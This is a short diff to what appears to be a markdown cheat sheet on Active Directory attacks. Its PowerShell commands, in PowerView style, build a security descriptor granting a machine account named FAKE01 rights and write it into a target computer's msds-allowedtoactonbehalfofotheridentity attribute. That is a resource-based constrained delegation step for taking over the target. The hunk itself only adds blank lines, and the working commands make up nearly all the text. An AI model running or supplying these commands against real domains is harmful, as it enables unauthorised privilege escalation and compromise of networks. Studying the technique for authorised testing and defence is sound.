@@ -34,8 +34,11 @@ Get-DomainComputer -Identity TARGET-PC | Get-ObjectAcl -ResolveGUIDs | Where-Obj
 
 ```powershell
 $FAKE01_SID = Get-DomainComputer FAKE01 -Properties objectsid | Select -Expand objectsid
+
 $SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$FAKE01_SID)"
+
 $SDBytes = New-Object byte[] ($SD.BinaryLength)
+
 $SD.GetBinaryForm($SDBytes, 0)
 
 Get-DomainComputer TARGET-PC | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}
